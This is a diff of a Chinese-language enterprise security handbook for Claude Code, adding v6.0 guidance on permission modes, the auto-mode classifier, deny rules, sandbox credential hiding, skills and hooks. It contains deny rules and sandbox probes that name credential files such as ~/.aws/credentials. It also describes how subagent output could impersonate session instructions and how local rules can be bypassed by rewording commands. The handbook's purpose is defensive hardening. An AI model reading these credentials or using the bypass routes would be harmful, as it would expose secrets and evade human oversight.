 | CLAUDE.md | 超過 200 行、含機密、含「寫好程式」之類空話 | 依 4.5 節判準刪減 | `wc -l CLAUDE.md`；逐行問「刪掉會不會犯錯」 |
 | 安全規則 | 只寫在 CLAUDE.md | 同時落在 `permissions.deny` 或 hook | 對每條安全規則找出對應的強制機制 |
 | `.claude/` 保護 | 任何人可改 hooks | CODEOWNERS ＋ 分支保護 | 開一個修改 hook 的測試 PR，確認需要 appsec 核准 |
+| 指示檔健檢（v6.0） | 直接套用 `/doctor prompt-audit` 的刪減 | 由規則負責人逐條決定並走 PR | PR 內有決定表，安全規則沒有被刪 |
+| 外部 repo 的信任（v6.0） | 看對話框就按同意 | 先以第 4.7.1 節指令檢查 | 能說出該 repo 有幾個 hook、各做什麼 |
 
 ---
 
@@ -1290,7 +1532,7 @@ flowchart TB
 | 模式（設定值） | 免詢問即可執行 | 適用情境 |
 | --- | --- | --- |
 | `default`（介面顯示 **Manual**，別名 `manual`） | 幾乎都要詢問 | 敏感工作、不熟悉的程式碼 |
-| `acceptEdits` | 讀取、檔案編輯，以及 `mkdir`、`touch`、`mv`、`cp` 等常見檔案指令 | 你正在盯著的迭代開發 |
+| `acceptEdits` | 讀取、檔案編輯，以及 `mkdir`、`touch` 等常見檔案指令（⚠️ **v6.0 更正**：`mv` 現在會先詢問，見第 5.2.3 節） | 你正在盯著的迭代開發 |
 | `plan` | 只讀；先探索、提出計畫，核准後才動手 | 需求分析、設計、陌生程式碼 |
 | `auto` | 全部，但每個動作由背景分類器審查 | 長時間任務、減少提示疲勞 |
 | `dontAsk` | 只有事先核准（allow）的工具；其餘直接拒絕 | 鎖定的 CI 與腳本 |
@@ -1302,13 +1544,13 @@ flowchart TB
 
 決定順序：`--permission-mode`（或 `--dangerously-skip-permissions`）→ settings 的 `permissions.defaultMode` → 內建預設。
 
-| 執行方式 | 內建起始模式（v2.1.296） |
+| 執行方式 | 內建起始模式（v2.1.296；v6.0 於 v2.1.357 複查） |
 | --- | --- |
 | 任一 settings 設 `permissions.disableAutoMode: "disable"` | `default` |
 | **終端機或 VS Code 互動 session** | **`auto`**（v2.1.283／2.1.284 起適用所有方案與 Provider） |
 | `claude -p`／Agent SDK，且會抓 feature flag | `default` |
 | `claude -p`／Agent SDK，不抓 feature flag（第三方 Provider、關閉遙測） | ⚠️ **v5.0 更正**：`default`（v2.1.302 起；v2.1.285～301 為 `auto`），見第 5.2.2 節 |
-| 組織採 HIPAA 配置且 session 符合資格 | `default` |
+| 組織採 HIPAA 配置且 session 符合資格 | ⚠️ **v6.0 更正**：v2.1.326 起終端機與 VS Code 為 `auto`（v2.1.285～325 為 `default`） |
 
 > 🚨 **企業意涵**：舊版教材常說「Enterprise 或 Bedrock 的開發者以 Manual 起始」——**這在 v2.1.283 後已不成立**。若貴司政策要求逐一確認，必須在 managed settings 明確設定；**CI 一律明確傳 `--permission-mode`**，不要依賴內建預設。
 
@@ -1336,6 +1578,37 @@ flowchart TB
 | 未給 allow 規則、要求以 Write 建立檔案 | 檔案未建立；結果 `subtype: "success"`、`permission_denials` 含 `Write`；**exit code 0** |
 
 > 🚨 **企業意涵**：只看 exit code 的 CI 會把「什麼都沒做」誤判為成功。CI 必須明確傳 `--permission-mode` 與 `--allowedTools`，並檢查 `permission_denials`（腳本見第 17.3.2 節）。
+
+#### 5.2.3 v6.0 更正：`acceptEdits` 不再自動執行 `mv`
+
+⚠️ **v6.0 更正**。官方 changelog（v2.1.340）說明 `acceptEdits` 對**每個** `mv` 都先詢問；但官方 permission-modes 頁在查證日仍把 `mv` 列為自動核准，兩者**不一致**，因此直接實測：
+
+🧪 **v6.0 實測**（本機 v2.1.357、Haiku 5.5，一般暫存目錄）：
+
+| 指令 | 模式 | 結果 |
+| --- | --- | --- |
+| `mv a.txt sub/a.txt` | `acceptEdits`、未給 allow 規則 | 檔案沒有移動；`permission_denials` 含該指令；`subtype: "success"`、**exit 0** |
+
+需要讓 CI 重新命名檔案時，明確授權：
+
+```bash
+claude -p "把 legacy/ 下的檔名改成 kebab-case" \
+  --permission-mode acceptEdits --permission-prompts none \
+  --allowedTools "Bash(git mv *),Bash(mv *)" --output-format json > claude-result.json
+```
+
+> 🔍 **這一節的方法比結論重要**：文件與 changelog 矛盾時，用一個 10 秒的 `claude -p` 測試決定，並記下版本。測試目錄**不要**放在 `~/.claude/` 底下——該處是受保護路徑，會因為別的原因被拒，讓你得到錯誤結論（本手冊第一次測試就踩到這個坑）。
+
+#### 5.2.4 v6.0 新增：2027-02-16 前必須完成的 auto／plan 準備
+
+🆕 **v6.0 新增**（官方 `permission-modes` 與 `auto-mode-classifier-billing` 頁）。官方公告了一個有**明確日期**的行為改變：
+
+| 日期 | 改變 | 影響對象 | 現在要做的事 |
+| --- | --- | --- | --- |
+| 2027-02-16 | auto mode 需要 v2.1.345 以上並使用伺服器端分類器審查，否則動作會被詢問或拒絕 | 走 LLM gateway、第三方雲、舊版 client | 提高版本下限；請 gateway 維運者放行審查請求 |
+| 2027-02-16 | plan mode 中原由分類器審查的 shell 指令，可能改為詢問使用者 | 使用 plan mode 的開發者 | 把常用的唯讀指令加入 allow 規則 |
+
+> 🔍 **如何驗證**：在每一種連線方式（直連、gateway、第三方雲）各開一個 session 執行 `/status`，**Auto mode server** 列應為 `Enabled`。把結果列成表，沒有 `Enabled` 的就是 2 月前要處理的清單。
 
 ### 5.3 auto mode 的分類器【官方】
 
@@ -1376,6 +1649,40 @@ claude auto-mode config                         # 套用你的設定後的有效
 >
 > ⚠️ v2.1.278 起分類器預設在**伺服器端**執行；走 LLM gateway 時若 gateway 改寫流量，可能退回本機分類器並產生額外費用。用 `/status` 的 **Auto mode server** 列確認。【官方】
 
+#### 5.3.1 v6.0 新增：auto mode 的信任範圍與預設允許的動作
+
+🆕 **v6.0 新增**。v2.1.345 收緊了 auto mode 的信任來源，同時有些「預設允許」的動作常被忽略：
+
+| 你以為 | 實際（v2.1.345+） | 該怎麼做 |
+| --- | --- | --- |
+| skill 或 subagent frontmatter 的 hook 回 `allow` 就會放行 | auto mode **忽略**這類 allow，仍交給分類器；`deny` 仍有效 | 要放行的固定動作寫進 settings 的 allow 規則或 settings hook |
+| 開了沙箱並設 `autoAllowBashIfSandboxed`，指令就不受檢 | auto mode 中沙箱指令**照樣受檢** | 不用調整；這是更安全的行為 |
+| auto mode 不會推送到 `main` | 預設**允許**推送到目前 repo 的任何分支，**包含預設分支** | `ask` 規則＋遠端分支保護（下例） |
+| 分類器會擋掉讀 `.env` | 讀取專案 `.env` 並送往它對應的 API 屬預設允許 | `Read(./.env)` deny 規則＋沙箱 |
+| 在對話中說「不要 push」就夠了 | 分類器會遵守，但該訊息被壓縮掉後**邊界會消失** | 長任務寫成 deny 或 ask 規則 |
+
+❌ 只靠分類器保護主幹：
+
+```json
+{ "permissions": { "defaultMode": "auto" } }
+```
+
+✅ 用確定性規則建立人工確認點（`defaultMode: "auto"` 放在使用者或 managed 設定）：
+
+```json
+{
+  "permissions": {
+    "defaultMode": "auto",
+    "ask": ["Bash(git push *)", "Bash(gh pr merge *)"],
+    "deny": ["Read(./.env)", "Bash(git push --force *)"]
+  }
+}
+```
+
+> 🚨 **企業意涵**：本機規則只比對指令字面，仍可能被改寫繞過。**真正保護主幹的是遠端的分支保護**（第 15.4 節），本機規則只是讓人有機會早一點說不。
+>
+> 🔍 **如何驗證**：在測試 repo 的 auto session 請 Claude「直接推到 main」：本機應跳出詢問；按下同意後，遠端仍應以分支保護拒絕。**兩道都要看到**。
+
 ### 5.4 權限規則語法【官方】
 
 ```json
@@ -1407,6 +1714,45 @@ claude auto-mode config                         # 套用你的設定後的有效
 
 👉 因此：**真正的紅線要用三道保險**——deny 規則（擋常見寫法）＋ `PreToolUse` hook（檢查完整指令與正規化後的參數，第 8 章）＋沙箱（擋子行程，5.6 節）。
 
+#### 5.4.2 v6.0 新增：`xargs`、shell 語法與 MCP 參數規則
+
+🆕 **v6.0 新增**。三個規則比對的改變，都做了實測或附上驗證方式：
+
+| 變更 | 版本 | 範例 |
+| --- | --- | --- |
+| `rm`、`sed` 等的 allow 規則**不再涵蓋** `xargs` 執行的指令 | 2.1.347 | `Bash(rm *)` 不再放行 `ls *.tmp \| xargs rm` |
+| SDK、`-p` 與 GitHub Actions 中，含 `$`、括號等 shell 語法的唯讀指令需要授權 | 2.1.347 | `grep -c "c$" a.txt` 需要 `Bash(grep *)` |
+| 可以依 **MCP 工具參數**寫 deny／ask 規則 | 2.1.352 | `mcp__github__create_pull_request(repo:acme-private*)` |
+
+🧪 **v6.0 實測**（v2.1.357、`--permission-mode dontAsk`）：
+
+| 指令 | 給的 allow 規則 | 結果 |
+| --- | --- | --- |
+| `ls a.txt \| xargs rm` | `Bash(rm *)`、`Bash(ls *)` | ❌ 被拒，檔案仍在 |
+| `grep -c "c$" a.txt` | 無 | ❌ 被拒（含 `$`） |
+| `grep -c ab a.txt` | 無 | ✅ 執行（單純的內建唯讀指令） |
+
+第二列最危險：審查型 job 少讀了資料，卻仍以 exit 0 結束。
+
+依參數限制 MCP 工具（只能寫在 settings 檔，且只支援 deny 與 ask）：
+
+```json
+{
+  "permissions": {
+    "deny": ["mcp__github__create_pull_request(repo:acme-private*)"],
+    "ask": ["mcp__jira__create_issue(project:SEC*)"]
+  }
+}
+```
+
+| ❌ 會被略過的寫法 | 原因 |
+| --- | --- |
+| `mcp__github(repo:x)` | 必須指名一個工具 |
+| `mcp__github__*(repo:x)` | 不支援工具萬用字元 |
+| 帶括號的 MCP **allow** 規則 | 參數規則只能 deny 或 ask |
+
+> 🔍 **如何驗證**：執行 `claude doctor`，被略過的規則會列在設定錯誤中。參數名稱不確定時，用 `claude -p "…" --output-format stream-json --verbose` 找到 `tool_use` 區塊，照 `input` 中的實際鍵名寫。
+
 ### 5.5 任何模式都不會自動核准的動作【官方】
 
 即使在 `bypassPermissions` 下：
@@ -1415,6 +1761,7 @@ claude auto-mode config                         # 套用你的設定後的有效
 - 需要使用者互動的工具（`AskUserQuestion`、標記 `requiresUserInteraction` 的 MCP 工具）
 - 針對關鍵路徑的 `rm`／`rmdir`（如 `rm -rf /`、`rm -rf ~`）——任何 allow 規則或 hook 都無法核准
 - `permissions.blockReadsOutsideWorkingDirectories` 開啟時，工作目錄外的讀取
+- 🆕 v6.0 補充：組織設為需詢問的 connector 工具、首次把檔案傳給 connector、訂閱 MCP events；另外 v2.1.347 起，macOS、Linux、WSL 上連**腳本內部**的 `rm` 也不得刪除家目錄、整顆磁碟或系統資料夾
 
 另外，Claude Code 對自身設定檔（如 `.claude/settings.json`、hooks、`.mcp.json`）有內建的 **protected paths** 保護：除 bypass 外，寫入這些檔案一律需要確認——避免 Claude 被誘導「自己給自己加權限」。
 
@@ -1429,7 +1776,7 @@ claude auto-mode config                         # 套用你的設定後的有效
 | 面向 | 預設行為 | 企業設定重點 |
 | --- | --- | --- |
 | 檔案寫入 | 工作目錄、session 暫存目錄、`--add-dir` 加入的目錄 | 以 `filesystem.denyWrite` 排除敏感子目錄 |
-| 檔案讀取 | 🚨 **整台電腦**（含 `~/.aws/credentials`、`~/.ssh/`） | **必須**以 `filesystem.denyRead` 或 `credentials` 封鎖 |
+| 檔案讀取 | 🚨 **幾乎整台電腦**；⚠️ **v6.0 更正**：v2.1.341 起預設隱藏 `~/.ssh`、`~/.aws` 等常見憑證，但不是全部（第 5.6.3 節） | 仍應以 `filesystem.denyRead` 或 `credentials` 補上未涵蓋的位置 |
 | 網路 | 不預先允許任何網域；首次存取新網域時詢問 | 以 `network.allowedDomains` 白名單；managed 層可設 `allowManagedDomainsOnly` |
 
 #### 5.6.1 範例：開發機沙箱設定（user 或 managed 層）🧪
@@ -1493,6 +1840,68 @@ claude auto-mode config                         # 套用你的設定後的有效
 
 > 🔍 **如何驗證**：執行 `/sandbox`，**Mode** 分頁應標示目前生效的模式；在沙箱中請 Claude 執行 `ls`，觀察是否出現權限提示。
 
+#### 5.6.3 v6.0 新增：預設隱藏的憑證，以及它沒有保護的部分
+
+🆕 **v6.0 新增**（官方 `sandboxing`、`sandbox-reference` 頁）。
+
+> 🚨 **先講結論**：官方文件明言 **Bash 沙箱不是安全邊界**——能決定 Claude 執行什麼指令的人（例如惡意 repo），就有辦法繞過它。沙箱用來降低意外與減少詢問；要隔離不受信任的程式碼，請用**容器或 VM**。
+
+| 憑證 | v2.1.341+ 預設 | 你要補的設定 |
+| --- | --- | --- |
+| `~/.ssh`（`known_hosts`、`*.pub` 等除外）、`~/.aws`、`~/.azure`、`~/.config/gcloud`、`~/.gnupg`、Vault、Okta、Terraform token | ✅ 隱藏 | 用 managed 固定 `credentials.preset: "standard"`，避免被關閉 |
+| `~/.npmrc`、`~/.kube/config`、`~/.docker/config.json`、GitHub CLI、Git HTTPS 憑證 | ❌ **仍可讀** | `filesystem.denyRead` |
+| 環境變數中的金鑰 | ❌ 仍可讀 | `credentials.envVars` |
+| 上述任何檔案，透過 Claude 的 `Read` 工具 | ❌ 不受沙箱限制 | `Read(~/.aws/**)` 等 deny 規則 |
+| hooks、本機 MCP server、`!` 指令、`excludedCommands`、沙箱外重試 | ❌ 在沙箱外執行 | hook 審查、MCP 允許清單、關閉沙箱外重試 |
+
+以下是可用於**受管 Linux／macOS 開發機**的 managed 範本：
+
+```json
+{
+  "permissions": {
+    "deny": ["Read(~/.ssh/**)", "Read(~/.aws/**)", "Read(~/.kube/**)", "Read(~/.npmrc)"]
+  },
+  "sandbox": {
+    "enabled": true,
+    "failIfUnavailable": true,
+    "allowUnsandboxedCommands": false,
+    "allowManagedExcludedCommandsOnly": true,
+    "filesystem": {
+      "denyRead": ["~/.kube", "~/.npmrc", "~/.docker/config.json", "~/.config/gh"],
+      "allowManagedReadPathsOnly": true
+    },
+    "network": {
+      "allowManagedDomainsOnly": true,
+      "allowedDomains": ["nexus.corp.acme.example", "github.corp.acme.example"]
+    },
+    "credentials": {
+      "preset": "standard",
+      "envVars": [{ "name": "GH_TOKEN", "mode": "deny" }]
+    }
+  }
+}
+```
+
+| ❌ 常見錯誤 | 後果 | ✅ 正確做法 |
+| --- | --- | --- |
+| 把上面的範本直接派送到原生 Windows | `enabled`＋`failIfUnavailable: true` 會讓 Claude Code **啟動即結束** | Windows 使用 WSL2，或為 Windows 派送另一份政策 |
+| 沙箱中 `aws` 失敗，就設 `preset: "none"` | 所有憑證一次全開 | 以 `filesystem.allowRead` 只開放單一檔案，並限定專案 |
+| 設了 `denyRead` 就認為 Claude 讀不到 | `Read` 工具不受沙箱管 | 同時寫 `Read(...)` deny 規則 |
+| 以為 `WebFetch(domain:x)` 只影響 WebFetch | 該 allow 規則**也會**開放沙箱連到該網域 | 審查 WebFetch 規則時一併當成網路白名單 |
+
+🔍 **如何驗證**（在 macOS、Linux 或 WSL2，於沙箱 session 中請 Claude 逐一執行；本手冊在原生 Windows 撰寫，**未實測**）：
+
+```bash
+cat ~/.aws/credentials          # 應失敗
+cat ~/.kube/config              # 應失敗（來自 denyRead）
+touch ~/sandbox-probe           # 應失敗（工作目錄外不可寫）
+curl -sS https://example.com    # 應失敗（不在白名單）
+```
+
+再請 Claude 用 `Read` 工具讀 `~/.aws/credentials`：這一步測的是 deny 規則，**只測沙箱會漏掉它**。測試時使用假的憑證檔。
+
+> ⚠️ 範本中的 `sandbox.allowManagedExcludedCommandsOnly`（v2.1.345）在查證日只見於 changelog，官方 settings-reference 尚未收錄。佈署前先在樣本機確認：由一般使用者在自己的設定加入 `excludedCommands`，該指令仍應在沙箱內執行（第 20.2.2 節）。
+
 ### 5.7 Checkpoint 與 `/rewind`：能復原什麼、不能復原什麼【官方】
 
 Claude Code 會在每次編輯前建立 checkpoint。按兩次 `Esc` 或執行 `/rewind` 可以回到先前的狀態（可選擇只還原程式碼、只還原對話，或兩者）。
@@ -1531,7 +1940,7 @@ git ls-files -z | xargs -0 grep -nP '[\x{200B}-\x{200F}\x{202A}-\x{202E}\x{2066}
 
 | 環境 | 權限模式 | 規則 | 沙箱 | Hooks |
 | --- | --- | --- | --- | --- |
-| 個人開發機（一般專案） | `auto`（或 `acceptEdits`） | 團隊 settings ＋ managed deny | 建議開啟 | 團隊安全 hooks |
+| 個人開發機（一般專案） | `auto`（或 `acceptEdits`） | 團隊 settings ＋ managed deny；`git push` 設 ask（第 5.3.1 節） | 建議開啟 | 團隊安全 hooks |
 | 個人開發機（機密專案） | `default` | managed 鎖定 `disableAutoMode` | 必須開啟 | `allowManagedHooksOnly` |
 | CI（唯讀審查） | `dontAsk` | `--allowedTools "Read,Grep,Glob"` | 容器隔離 | 不需要 |
 | CI（自動修復） | `acceptEdits` ＋ `--permission-prompts none` | 明確 `--allowedTools` 白名單 | 容器隔離、無對外網路或白名單 | 安全 hooks |
@@ -1577,6 +1986,11 @@ git ls-files -z | xargs -0 grep -nP '[\x{200B}-\x{200F}\x{202A}-\x{202E}\x{2066}
 | 沙箱自動核准（v5.0） | 以為開沙箱就免詢問 | v2.1.325 起須設 `sandbox.autoAllowBashIfSandboxed: true` | `/sandbox` 的 Mode 分頁 |
 | 無人值守設定（v5.0） | 為了不卡住而用 bypass | `denyInsteadOfPrompting`＋`blockWritesOutsideWorkingDirectories` | 寫入 `~/block-test.txt` 應被拒；transcript 有拒絕紀錄 |
 | `allowNestedUserNamespaces`（v5.0） | 在一般開發機開啟以便跑 Chromium | 只在專用容器開啟並記錄理由 | 審查 settings diff |
+| `acceptEdits` 說明（v6.0） | 「`mv`、`cp` 都免詢問」 | v2.1.340 起 `mv` 需要核准；CI 加 `Bash(mv *)` | `claude -p` 要求 `mv`，檢查 `permission_denials` |
+| 批次指令的 allow 規則（v6.0） | 以為 `Bash(rm *)` 涵蓋 `xargs rm` | 改成直接執行，或為 `xargs` 另寫規則並審查 | 依第 5.4.2 節實測表重跑一次 |
+| 主幹保護（v6.0） | 相信 auto mode 不會推 `main` | ask 規則＋遠端分支保護 | 測試 repo 實推一次，遠端應拒絕 |
+| 沙箱憑證（v6.0） | 「沙箱已隱藏所有憑證」 | 補 `denyRead`、`envVars` 與 `Read` deny 規則 | 第 5.6.3 節四個探測指令＋一次 `Read` |
+| 沙箱定位（v6.0） | 用沙箱跑不受信任的 repo | 用容器或 VM | 架構圖上能指出隔離邊界在哪裡 |
 
 ---
 
@@ -1690,6 +2104,8 @@ disallowed-tools: Edit Write
 
 > ⚠️ **`!` 動態注入會在叫用時執行 shell 指令**，且指令以非 0 結束會中止整個 skill。若貴司允許來自 repo 的 skill，請在 managed settings 設 `disableSkillShellExecution: true`，否則一個被合併的惡意 skill 可以在叫用時執行任意指令。【官方】上例的 `git diff --stat` 是唯讀指令；**任何 `!` 指令都應在 PR 審查時被逐一檢視。**
 
+> 🆕 **v6.0 新增：攔下 skill 的 `!` 指令**。`PreToolUse` hook **不會**對 `!` 注入指令觸發，所以 `guard_bash.py` 原本看不到它們。v2.1.332 起可用新事件 `PreSkillShellCommand` 補上這個缺口，設定見第 8.9.2 節。
+
 ### 6.5 範本三：有副作用的 Skill（發佈說明草稿）【建議】
 
 ```markdown
@@ -1708,11 +2124,15 @@ allowed-tools: Bash(git log *) Bash(git tag *) Read
 
 為什麼 `disable-model-invocation: true`：這個 skill 會寫檔；**有副作用的 skill 只應由人觸發**。設了之後它的描述也不會常駐 context，還能省 token。【官方】
 
+> ⚠️ **v6.0 更正：名稱衝突**。v2.1.345 起內建的 `/release-notes` 改名為 `/changelog`，但**舊名仍可使用**。自訂 skill 若也叫 `release-notes`，使用者可能不確定執行到哪一個。新專案建議改名為 `draft-release-notes`；已在使用的團隊，升級後在 `/` 選單確認顯示的是專案版本的描述。
+
 ### 6.6 內建 Skills 與 SSDLC 用途【官方】
 
 | 指令 | 用途 | SSDLC 使用時機 |
 | --- | --- | --- |
-| `/code-review` | 對目前變更做程式碼審查（v2.1.218 起預設在背景 forked subagent 執行）；`/review` 為其別名 | PR 前自我審查 |
+| `/code-review` | 對目前變更找 bug（v2.1.218 起預設在背景 forked subagent 執行）；⚠️ v6.0：v2.1.328 起只回報 bug 與 CLAUDE.md 違規，清理類建議改用 `/simplify` | PR 前自我審查 |
+| `/ship`、`/steward` | 🆕 v6.0：提交、推送、開 PR、審查並持續看顧到合併；不會自行合併 | 個人 PR 流程（治理風險見第 15.3.5 節） |
+| `/eval-builder` | 🆕 v6.0：用歷史 PR 建立審查品質測試集（公開 beta） | 校準 `REVIEW.md`（第 15.5.1 節） |
 | `/simplify` | 只做清理與簡化建議，**不找 bug** | 重構階段 |
 | `/verify` | 建置並執行以驗證變更 | 實作完成後 |
 | `/run` | 啟動並操作應用程式 | 端對端手動驗證 |
@@ -1766,6 +2186,31 @@ allowed-tools: Bash(./mvnw -q verify), Bash(gitleaks detect *), Read, Grep
 
 > 🔍 **如何驗證**：建立 `verify` skill 後，請 Claude 完成一個小修改並 commit；transcript（`Ctrl+O`）中應看到 commit 前先叫用 `/verify`。
 
+#### 6.6.2 v6.0 新增：Skill 的載入、參數與排程變更
+
+🆕 **v6.0 新增**
+
+| 變更 | 版本 | 要做的事 |
+| --- | --- | --- |
+| `claude -p "/skill-name"` 建構失敗時回傳 exit 1 | 2.1.346 | CI 可以直接以 exit code 發現 skill 壞掉 |
+| `$N` 緊接在一兩個大寫字母之後（如 `ID$0`）不展開 | 2.1.347 | 改用 `$ARGUMENTS[0]`（索引從 **0** 起算） |
+| MCP server 也能提供 skill | 2.1.353 | 來源多了一種；管理員可用 `disableDirectMcpSkills` 控制 |
+| 週期性排程與 `/loop` 的期限由 7 天改為 **30 天** | 2.1.330 | 重新盤點長期排程；舊版建立的任務維持 7 天 |
+
+❌ 會送出字面文字 `ID$0`：
+
+```markdown
+查詢工單 ID$0 並整理驗收條件。
+```
+
+✅ 明確使用參數變數：
+
+```markdown
+查詢工單 ID$ARGUMENTS[0] 並整理驗收條件。
+```
+
+> 🔍 **如何驗證**：叫用 skill 後按 `Ctrl+O` 看 transcript 中**實際送出**的文字，確認參數已被替換。在 CI 中則先跑 `claude -p "/skill-name 測試參數"; echo $?`。
+
 ### 6.7 Skill 的測試與維護【建議】
 
 Skill 是「會被 AI 執行的程式」，應該像程式一樣測試：
@@ -1809,6 +2254,8 @@ keep-coding-instructions: true
 | commit 前驗證（v5.0） | 另寫 hook 攔 `git commit` 來跑測試 | 建立名為 `verify` 的專案 skill | transcript 中 commit 前先叫用 `/verify` |
 | 排程中的 skill（v5.0） | 夜間 `/loop` 卡在 skill 的詢問 | `permissions.allow` 加入 `Skill(name)` | 白天以 `/loop 1m` 試跑 |
 | skill 目錄名（v5.0） | 名稱含全形空白或零寬字元 | 只用 ASCII 小寫、數字與連字號 | `/skills` 清單是否列出 |
+| skill 參數（v6.0） | `ID$0` 期待展開；把 `$1` 當成第一個參數 | `$ARGUMENTS[0]` 是第一個參數 | transcript 中的實際提示文字 |
+| 自訂 skill 名稱（v6.0） | 與內建指令同名（如 `release-notes`） | 用動詞開頭的專屬名稱 | `/` 選單只出現一個同名項目 |
 
 ---
 
@@ -1914,7 +2361,7 @@ maxTurns: 25
 claude --agent code-reviewer          # 整個 session 以此 agent 執行
 ```
 
-模型解析順序：叫用時指定 → subagent 的 `model` → `CLAUDE_CODE_SUBAGENT_MODEL` → 主對話模型。巢狀深度預設 3 層、同時執行上限 20 個（可用環境變數調整）。
+模型解析順序：叫用時指定 → subagent 的 `model` → `CLAUDE_CODE_SUBAGENT_MODEL` → 主對話模型。巢狀深度預設 3 層；⚠️ **v6.0 更正**：同時執行上限自 v2.1.349 起依記憶體決定——超過 4 GB 的機器為 **64 個**，4 GB 以下為 32 個（先前為 20 個），可用 `CLAUDE_CODE_MAX_CONCURRENT_SUBAGENTS` 調整。
 
 v2.1.277 起，subagent 的回傳結果會以「subagent 輸出」標頭包裝並縮排，**避免 subagent 的結果偽裝成 session 指示**——這是對 prompt injection（ASI07）的內建防護。【官方】
 
@@ -1933,6 +2380,30 @@ v2.1.277 起，subagent 的回傳結果會以「subagent 輸出」標頭包裝�
 **Subagent 輸出掃描（官方，prompt injection 的最後一道標記）**：主對話讀取 subagent 報告前，Claude Code 會在模仿系統輸出的文字（`<system-reminder>`、以 `Human:`／`Assistant:` 開頭的行）中插入反斜線；報告提到 `bypassPermissions` 或 `--dangerously-skip-permissions` 時，前面會加一行 `[harness: subagent output matched instruction-shaped pattern(s): …`。這個掃描**不判斷**內容是否惡意，也不改變權限檢查。
 
 > 🔍 **人工審查要點**：審查 AI 產出的報告時，看到 `[harness: …]` 標記行就要回頭檢查 subagent 讀過的外部來源（issue 內文、網頁、相依套件 README），這正是 OWASP ASI01（目標劫持）的典型路徑。
+
+#### 7.4.2 v6.0 新增：平行上限提高後的成本與品質控制
+
+🆕 **v6.0 新增**。上限從 20 提高到 64，代表同一句「檢查所有模組」可能同時啟動三倍的 agent。上限是安全閥，不是目標值：
+
+```json
+{
+  "env": {
+    "CLAUDE_CODE_MAX_CONCURRENT_SUBAGENTS": "8"
+  }
+}
+```
+
+| 情境 | 建議上限【建議】 | 理由 |
+| --- | --- | --- |
+| 一般開發機 | 8 | 人來得及讀完回報；避免建置互相搶資源 |
+| 大型唯讀盤點 | 16–32 | 只讀不寫，衝突風險低 |
+| CI | 4 | runner 記憶體有限；成本可預測 |
+
+❌ 「用 60 個 agent 把所有 service 重構一遍。」——沒有人能審查 60 份同時產生的變更。
+
+✅ 「先用 3 個唯讀 agent 盤點，輸出一張表：模組｜問題｜證據（檔案:行號）。我核准後，再一次處理一個模組，每個模組一個 PR。」
+
+> 🔍 **人工審查要點**：平行度的真正上限是**人的審查量**。估算方式：團隊一天能認真審查的 diff 行數 ÷ 每個 agent 平均產出行數。超出的部分只會變成沒人看的核准。
 
 ### 7.5 平行化的五種方式比較【官方】
 
@@ -2018,6 +2489,7 @@ claude --agent code-reviewer -p "審查 feature-order-cancel 分支相對 main �
 | reviewer 的審查結果 | 直接當成核准依據 | 作為人審的輸入，人做最終判斷 | PR 中應同時有 AI 審查連結與人類 approve |
 | fresh-context 審查（v5.0） | 以為 fork 出來的 subagent 是 fresh context | fork 繼承完整對話；審查用具名 subagent，或以 `Agent(fork)` deny 規則禁止 fork | 檢查 transcript 中 Agent 呼叫的 `subagent_type` |
 | subagent 報告（v5.0） | 忽略 `[harness: …]` 標記行 | 視為可疑，追查 subagent 讀過的來源 | `Ctrl+O` 檢視 transcript |
+| 平行上限（v6.0） | 引用「最多 20 個」，或放任用到 64 個 | 以環境變數設為審查得完的數量 | `/tasks` 觀察同時執行數；對照當日審查完成的 PR 數 |
 
 ---
 
@@ -2052,9 +2524,12 @@ CLAUDE.md、rules、skills 都是「Claude 會讀、會嘗試遵守」的**建�
 | `SessionStart`／`SessionEnd` | session 開始／結束 | ❌ | 環境檢查、稽核摘要 |
 | `PreCompact` | context 壓縮前 | ✅ 阻擋壓縮 | 保存關鍵狀態 |
 | `PreModelSwitch` | 切換模型前 | ✅ | 模型治理 |
+| `PreSkillShellCommand` | 🆕 v6.0（v2.1.332+）：skill 的 `!` 指令執行前 | ✅ 阻擋該指令，skill 照常載入 | 攔截 repo skill 夾帶的 shell 指令 |
+| `Interrupt` | 🆕 v6.0（v2.1.335+）：一輪被中斷時 | ❌ | 區分是人、其他 session 還是系統中斷，供稽核 |
+| `PostModelSwitch` | 🆕 v6.0：模型實際切換後 | ❌ | 記錄審查途中模型是否改變 |
 | `Elicitation` | MCP server 要求使用者輸入時 | ✅ 拒絕 | 稽核或拒絕非核准 server 的請求 |
 
-完整事件清單（約 30 個）請見官方 hooks 頁或〈Claude Code 企業級軟體開發教學手冊〉第 19 章。
+完整事件清單（⚠️ v6.0：約 37 個）請見官方 hooks 頁或〈Claude Code 企業級軟體開發教學手冊〉第 19 章。
 
 ### 8.3 設定結構與退出碼語意【官方】
 
@@ -2081,6 +2556,8 @@ CLAUDE.md、rules、skills 都是「Claude 會讀、會嘗試遵守」的**建�
 
 結構是三層：**事件 → matcher 群組陣列 → hooks 陣列**。舊教材常見的 `"PostToolUse": [{"matcher": "...", "command": "..."}]`（少了內層 `hooks` 陣列）是**錯誤格式**。
 
+> 📌 上例為了說明結構只寫 `"matcher": "Bash"`；實際佈署的守門 hook 請用 `"Bash|PowerShell"`（第 8.5.1 節）。
+
 | 欄位 | 說明 |
 | --- | --- |
 | `type` | `command`、`http`、`mcp_tool`、`prompt`、`agent` |
@@ -2088,7 +2565,7 @@ CLAUDE.md、rules、skills 都是「Claude 會讀、會嘗試遵守」的**建�
 | `command`（無 `args`） | shell form：交給 bash（或 Windows 無 Git Bash 時的 PowerShell）解譯 |
 | `if` | 以權限規則語法進一步過濾，如 `"Bash(git *)"`、`"Edit(*.ts)"` |
 | `timeout` | 秒；command 預設 600 |
-| `onFailure` | `"continue"`（預設）或 `"block"`；v2.1.295+ |
+| `onFailure` | `"continue"`（預設）或 `"block"`；`command`、`http` 為 v2.1.295+，`mcp_tool` 為 v2.1.328+ |
 | `async`／`asyncRewake` | 背景執行 |
 
 | 結果 | 意義 |
@@ -2102,6 +2579,56 @@ CLAUDE.md、rules、skills 都是「Claude 會讀、會嘗試遵守」的**建�
 >
 > 1. **exit 1 不會阻擋。** 用 exit 1 表示「拒絕」的 hook，等於沒有作用。
 > 2. **hook 回傳 `allow` 不能繞過 deny 或 ask 規則。** Claude Code 不論 hook 回傳什麼，都會照樣評估 deny 與 ask 規則——hook 只能讓事情「更嚴格」，不能讓 managed 的 deny 失效。
+
+#### 8.3.1 v6.0 新增：把權限規則寫進 matcher，是最常見的靜默失效
+
+🆕 **v6.0 新增**。網路上的 hook 範例常把 `Bash(git commit *)` 直接寫在 `matcher`。`matcher` 比對的是**工具名稱**，沒有任何工具叫這個名字，所以 hook **永遠不會執行，也不會報錯**。
+
+❌ 錯誤——不會觸發：
+
+```json
+{
